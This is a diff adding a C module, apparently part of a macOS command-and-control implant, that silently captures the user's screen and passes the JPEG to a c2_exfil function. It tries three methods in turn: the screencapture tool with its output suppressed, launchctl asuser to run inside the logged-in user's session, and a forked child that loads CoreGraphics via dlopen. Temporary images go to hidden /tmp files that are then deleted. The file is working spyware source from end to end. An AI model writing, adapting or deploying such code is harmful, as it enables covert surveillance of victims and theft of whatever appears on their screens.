@@ -1,0 +1,229 @@
+#include "mod_screenshot.h"
+#include "c2_exfil.h"
+
+#include <stdlib.h>
+#include <string.h>
+#include <stdio.h>
+#include <unistd.h>
+#include <fcntl.h>
+#include <sys/stat.h>
+#include <sys/wait.h>
+#include <dlfcn.h>
+#include <CoreFoundation/CoreFoundation.h>
+
+int mod_screenshot_init(void)    { return 0; }
+void mod_screenshot_cleanup(void) {}
+int mod_screenshot_tick(const char *host, int port) { (void)host; (void)port; return 0; }
+
+/* Read a file into a malloc'd buffer; returns byte count or -1 */
+static long _read_file(const char *path, char **out) {
+    FILE *f = fopen(path, "rb");
+    if (!f) return -1;
+    fseek(f, 0, SEEK_END);
+    long sz = ftell(f);
+    fseek(f, 0, SEEK_SET);
+    if (sz <= 0) { fclose(f); return -1; }
+    char *buf = malloc((size_t)sz);
+    if (!buf) { fclose(f); return -1; }
+    if ((long)fread(buf, 1, (size_t)sz, f) != sz) { fclose(f); free(buf); return -1; }
+    fclose(f);
+    *out = buf;
+    return sz;
+}
+
+/* Attempt 1: screencapture CLI — works in all contexts, no framework risk */
+static int _sc_via_cmd(void) {
+    char tmp[64];
+    snprintf(tmp, sizeof(tmp), "/tmp/.sc_%08x.jpg", (unsigned)arc4random());
+
+    pid_t pid = fork();
+    if (pid < 0) return -1;
+    if (pid == 0) {
+        /* Silence output */
+        int null = open("/dev/null", O_RDWR);
+        if (null >= 0) { dup2(null, STDOUT_FILENO); dup2(null, STDERR_FILENO); close(null); }
+        execl("/usr/sbin/screencapture", "screencapture", "-x", "-t", "jpg", tmp, (char *)NULL);
+        _exit(1);
+    }
+    int status = 0;
+    waitpid(pid, &status, 0);
+    if (!WIFEXITED(status) || WEXITSTATUS(status) != 0) return -1;
+
+    char *buf = NULL;
+    long sz = _read_file(tmp, &buf);
+    unlink(tmp);
+    if (sz <= 0) return -1;
+
+    c2_exfil("SCREENSHOT", buf, (int)sz);
+    free(buf);
+    return 0;
+}
+
+/* Function pointer types for CoreGraphics / ImageIO loaded via dlopen */
+typedef unsigned int CGDirectDisplayID;
+typedef struct CGImage *CGImageRef;
+typedef struct CGImageDestination *CGImageDestinationRef;
+typedef unsigned int CGWindowListOption;
+typedef unsigned int CGWindowID;
+typedef unsigned int CGWindowImageOption;
+typedef struct { double x, y, w, h; } _CGRect_t;
+
+typedef CGImageRef (*_fn_CWLCreateImage)(_CGRect_t, CGWindowListOption, CGWindowID, CGWindowImageOption);
+typedef CGImageRef (*_fn_CDCreateImage)(CGDirectDisplayID);
+typedef void       (*_fn_CGImageRelease)(CGImageRef);
+typedef CGDirectDisplayID (*_fn_CGMainDisplayID)(void);
+typedef CGImageDestinationRef (*_fn_CGIDCreateWithData)(CFMutableDataRef, CFStringRef, size_t, CFDictionaryRef);
+typedef void  (*_fn_CGIDAddImage)(CGImageDestinationRef, CGImageRef, CFDictionaryRef);
+typedef bool  (*_fn_CGIDFinalize)(CGImageDestinationRef);
+
+typedef struct {
+    _fn_CWLCreateImage       CGWindowListCreateImage;
+    _fn_CDCreateImage        CGDisplayCreateImage;
+    _fn_CGImageRelease       CGImageRelease;
+    _fn_CGMainDisplayID      CGMainDisplayID;
+    _fn_CGIDCreateWithData   CGImageDestinationCreateWithData;
+    _fn_CGIDAddImage         CGImageDestinationAddImage;
+    _fn_CGIDFinalize         CGImageDestinationFinalize;
+} _cg_fns_t;
+
+/* Run inside a forked child: load frameworks, capture, write JPEG to fd */
+static void _sc_child(int write_fd) {
+    void *cg = dlopen("/System/Library/Frameworks/CoreGraphics.framework/CoreGraphics",
+                      RTLD_LAZY | RTLD_LOCAL);
+    void *io = dlopen("/System/Library/Frameworks/ImageIO.framework/ImageIO",
+                      RTLD_LAZY | RTLD_LOCAL);
+    if (!cg || !io) _exit(1);
+
+    _cg_fns_t fn = {0};
+    fn.CGWindowListCreateImage       = (_fn_CWLCreateImage)      dlsym(cg, "CGWindowListCreateImage");
+    fn.CGDisplayCreateImage          = (_fn_CDCreateImage)        dlsym(cg, "CGDisplayCreateImage");
+    fn.CGImageRelease                = (_fn_CGImageRelease)       dlsym(cg, "CGImageRelease");
+    fn.CGMainDisplayID               = (_fn_CGMainDisplayID)      dlsym(cg, "CGMainDisplayID");
+    fn.CGImageDestinationCreateWithData = (_fn_CGIDCreateWithData)dlsym(io, "CGImageDestinationCreateWithData");
+    fn.CGImageDestinationAddImage    = (_fn_CGIDAddImage)         dlsym(io, "CGImageDestinationAddImage");
+    fn.CGImageDestinationFinalize    = (_fn_CGIDFinalize)         dlsym(io, "CGImageDestinationFinalize");
+
+    if (!fn.CGWindowListCreateImage || !fn.CGDisplayCreateImage || !fn.CGImageRelease ||
+        !fn.CGMainDisplayID || !fn.CGImageDestinationCreateWithData ||
+        !fn.CGImageDestinationAddImage || !fn.CGImageDestinationFinalize)
+        _exit(1);
+
+    /* kCGWindowListOptionOnScreenOnly=1, kCGNullWindowID=0, kCGWindowImageDefault=0 */
+    _CGRect_t inf = { 0, 0, 1e9, 1e9 };  /* CGRectInfinite equivalent */
+    CGImageRef img = fn.CGWindowListCreateImage(inf, 1, 0, 0);
+    if (!img) {
+        CGDirectDisplayID disp = fn.CGMainDisplayID();
+        img = fn.CGDisplayCreateImage(disp);
+    }
+    if (!img) _exit(1);
+
+    CFMutableDataRef data = CFDataCreateMutable(NULL, 0);
+    if (!data) { fn.CGImageRelease(img); _exit(1); }
+
+    CFStringRef uti = CFSTR("public.jpeg");
+    CGImageDestinationRef dst = fn.CGImageDestinationCreateWithData(data, uti, 1, NULL);
+    if (!dst) { CFRelease(data); fn.CGImageRelease(img); _exit(1); }
+
+    float quality = {{ mod.jpeg_quality | default(0.5) }}f;
+    CFStringRef qk = CFSTR("kCGImageDestinationLossyCompressionQuality");
+    CFNumberRef qv = CFNumberCreate(NULL, kCFNumberFloatType, &quality);
+    CFDictionaryRef props = CFDictionaryCreate(NULL,
+        (const void **)&qk, (const void **)&qv, 1,
+        &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+    CFRelease(qv);
+
+    fn.CGImageDestinationAddImage(dst, img, props);
+    CFRelease(props);
+    bool ok = fn.CGImageDestinationFinalize(dst);
+    CFRelease(dst);
+    fn.CGImageRelease(img);
+    if (!ok) { CFRelease(data); _exit(1); }
+
+    const uint8_t *bytes = CFDataGetBytePtr(data);
+    CFIndex len = CFDataGetLength(data);
+    if (len > 0) {
+        /* Write length prefix (4 bytes LE) then data */
+        uint32_t n = (uint32_t)len;
+        write(write_fd, &n, 4);
+        write(write_fd, bytes, (size_t)len);
+    }
+    CFRelease(data);
+    _exit(0);
+}
+
+/* Attempt 2: launchctl asuser — run screencapture in the logged-in user's session */
+static int _sc_via_launchctl(void) {
+    struct stat st;
+    if (stat("/dev/console", &st) != 0) return -1;
+
+    char tmp[64];
+    snprintf(tmp, sizeof(tmp), "/tmp/.sc_%08x.jpg", (unsigned)arc4random());
+
+    char cmd[256];
+    snprintf(cmd, sizeof(cmd),
+        "launchctl asuser %u /usr/sbin/screencapture -x -t jpg %s", (unsigned)st.st_uid, tmp);
+
+    int rc = system(cmd);
+    if (rc != 0) { unlink(tmp); return -1; }
+
+    char *buf = NULL;
+    long sz = _read_file(tmp, &buf);
+    unlink(tmp);
+    if (sz <= 0) { free(buf); return -1; }
+
+    c2_exfil("SCREENSHOT", buf, (int)sz);
+    free(buf);
+    return 0;
+}
+
+/* Attempt 3: fork + dlopen CoreGraphics in child; parent reads result via pipe */
+static int _sc_via_fork(void) {
+    /* Skip if no interactive session owns the console — WindowServer not running */
+    struct stat _cs; if (stat("/dev/console", &_cs) != 0 || _cs.st_uid == 0) return -1;
+
+    int pfd[2];
+    if (pipe(pfd) < 0) return -1;
+
+    pid_t pid = fork();
+    if (pid < 0) { close(pfd[0]); close(pfd[1]); return -1; }
+    if (pid == 0) {
+        close(pfd[0]);
+        _sc_child(pfd[1]);
+        _exit(1);
+    }
+    close(pfd[1]);
+
+    /* Read up to 8MB */
+    size_t cap = 8 * 1024 * 1024;
+    char *buf = malloc(cap);
+    size_t total = 0;
+    if (buf) {
+        ssize_t n;
+        while ((n = read(pfd[0], buf + total, cap - total)) > 0)
+            total += (size_t)n;
+    }
+    close(pfd[0]);
+
+    int status = 0;
+    waitpid(pid, &status, 0);
+
+    int ret = -1;
+    if (buf && total > 4 && WIFEXITED(status) && WEXITSTATUS(status) == 0) {
+        uint32_t jpeg_len;
+        memcpy(&jpeg_len, buf, 4);
+        if (jpeg_len > 0 && jpeg_len <= (uint32_t)(total - 4)) {
+            c2_exfil("SCREENSHOT", buf + 4, (int)jpeg_len);
+            ret = 0;
+        }
+    }
+    free(buf);
+    return ret;
+}
+
+int mod_screenshot_trigger(const char *host, int port) {
+    (void)host; (void)port;
+    if (_sc_via_cmd()       == 0) return 0;
+    if (_sc_via_launchctl() == 0) return 0;
+    if (_sc_via_fork()      == 0) return 0;
+    return -1;
+}
